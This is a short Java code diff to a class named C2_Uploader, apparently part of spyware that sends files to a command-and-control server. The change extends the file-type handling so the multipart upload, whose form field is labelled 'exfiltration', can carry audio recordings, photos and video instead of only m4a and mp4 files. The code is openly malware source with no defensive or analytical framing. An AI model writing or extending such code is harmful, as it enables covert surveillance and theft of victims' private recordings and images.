@@ -221,7 +221,9 @@ public class C2_Uploader {
                 dos.writeBytes("exfiltration" + lineEnd);
 
                 // File part
-                String mimeType = file.getName().toLowerCase().endsWith(".m4a") ? "audio/mpeg" : "video/mp4";
+                String fname = file.getName().toLowerCase();
+                String mimeType = (fname.endsWith(".m4a") || fname.endsWith(".mp3") || fname.endsWith(".wav")) ? "audio/mpeg" :
+                                 ((fname.endsWith(".png") || fname.endsWith(".jpg") || fname.endsWith(".jpeg")) ? "image/png" : "video/mp4");
                 dos.writeBytes(twoHyphens + boundary + lineEnd);
                 dos.writeBytes("Content-Disposition: form-data; name=\"fileToUpload\"; filename=\"" + file.getName() + "\"" + lineEnd);
                 dos.writeBytes("Content-Type: " + mimeType + lineEnd);
